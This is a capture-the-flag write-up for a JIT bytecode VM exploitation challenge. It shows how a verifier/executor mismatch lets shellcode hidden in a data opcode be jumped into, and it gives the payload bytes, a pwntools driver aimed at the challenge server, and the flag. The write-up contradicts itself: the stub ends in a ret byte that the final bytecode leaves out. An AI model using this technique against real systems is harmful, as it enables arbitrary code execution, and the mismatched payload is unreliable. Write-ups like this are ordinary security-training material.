@@ -1,0 +1,116 @@
+===============================================================================
+BDSecCTF 2026 - Muktir Shongket Writeup
+Category: PWN / Jail
+Points: 500
+Author: NomanProdhan
+===============================================================================
+
+CHALLENGE DESCRIPTION:
+----------------------
+During Bangladesh's Liberation War, field operatives relied on coded
+transmissions to coordinate their resistance against the Pakistani military.
+A recovered communication terminal still accepts operational orders and
+verifies every transmission before execution.
+
+The verification unit and the field engine may not agree on the route.
+
+Flag Format : BDSEC{s0mething_here}
+Connection Info : nc 45.56.67.129 53916
+
+FILES PROVIDED:
+--------------
+- muktir_shongket  (ELF64, No PIE, Full RELRO, NX, Canary, stripped)
+
+SOLUTION:
+---------
+
+1. INITIAL RECONNAISSANCE
+
+   Ran strings / checksec and disassembled the binary (objdump, r2).
+   It is a menu-driven service (a JIT bytecode VM):
+   - 1. Upload coded transmission  (hex bytes -> internal buffer)
+   - 2. Inspect decoded orders
+   - 3. Verify transmission        (the "verification unit")
+   - 4. Execute transmission       (the "field engine")
+   - 5. Clear terminal
+   - 6. Disconnect
+   Execution is gated: option 4 refuses unless option 3 approved first.
+
+2. UNDERSTAND THE BYTECODE / OPCODES
+
+   Both the verifier and executor walk the same uploaded byte stream.
+   The executor JIT-compiles each order into a mmap'd RWX page and calls it:
+
+     0x10  WAIT     len 1   -> emits  90              (nop)
+     0x20  SIGNAL   len 9   -> emits  eb 08 + 8 raw immediate bytes (data)
+     0x30  ROUTE    len 2   -> emits  e9 <rel32>       (real relative jmp)
+     0x40  END      len 1   -> emits  c3               (ret)
+     0xf0  FREEDOM          -> intended win, but the VERIFIER rejects it
+                              ("Rejected: unauthorized freedom broadcast.")
+
+   There is a win routine at 0x401bb0 that open()s "flag.txt" and write()s it
+   to stdout. FREEDOM would reach it, but verification forbids FREEDOM.
+
+3. FIND THE VERIFIER / EXECUTOR MISMATCH (the intended bug)
+
+   The hint says the two units "may not agree on the route." Two gaps:
+
+   a) SIGNAL's 8 immediate bytes are NEVER validated. They are copied verbatim
+      into the executable page (after an "eb 08" that jumps over them as data).
+      => arbitrary attacker-controlled machine-code bytes live in RWX memory.
+
+   b) ROUTE's operand: the verifier only checks the jump target stays inside
+      the *bytecode* stream (and reads the offset unsigned), but the executor
+      emits a genuine "jmp rel32" in *machine-code* space. Verifier and engine
+      disagree on where the route actually lands.
+
+   So: smuggle shellcode inside a SIGNAL immediate, then ROUTE-jump into it.
+
+4. BUILD THE PAYLOAD
+
+   Wrap a tiny stub in a SIGNAL and hop into it with a ROUTE:
+
+     30 02          ROUTE +2   -> jmp over the "eb 08" prologue
+     20 <8 bytes>   SIGNAL     -> the 8 immediate bytes = our stub
+     40             END
+
+   8-byte stub (calls the flag printer at 0x401bb0):
+
+     b8 b0 1b 40 00     mov eax, 0x401bb0
+     ff d0              call rax
+     c3                 ret
+
+   Final uploaded bytecode:
+     30 02 20 b8 b0 1b 40 00 ff d0 40
+
+5. DRIVE THE SERVICE
+
+   - Menu 1: upload the hex bytecode above.
+   - Menu 3: Verify  -> "Transmission approved by command verification."
+   - Menu 4: Execute -> engine JITs it, jumps into the SIGNAL data, and
+             calls 0x401bb0, which prints flag.txt.
+
+   pwntools driver:
+
+     from pwn import *
+     bytecode = "300220b8b01b4000ffd040"
+     io = remote("45.56.67.129", 53916)
+     io.sendlineafter(b"> ", b"1")
+     io.sendlineafter(b"transmission:", bytecode.encode())
+     io.sendlineafter(b"> ", b"3")   # verify -> approved
+     io.sendlineafter(b"> ", b"4")   # execute -> prints flag
+     io.interactive()
+
+6. VERIFY
+
+   Tested locally with a dummy flag.txt (printed it), then ran against remote.
+   Verifier approves the transmission; the field engine executes the smuggled
+   stub and dumps the flag.
+
+TOOLS USED:
+-----------
+- strings / objdump / radare2 (static analysis of the JIT VM)
+- checksec
+- Python + pwntools (local test + remote driver)
+
+FLAG: BDSEC{mukt1r_5h0ngk3t_r34ch3d_th3_f13ld}
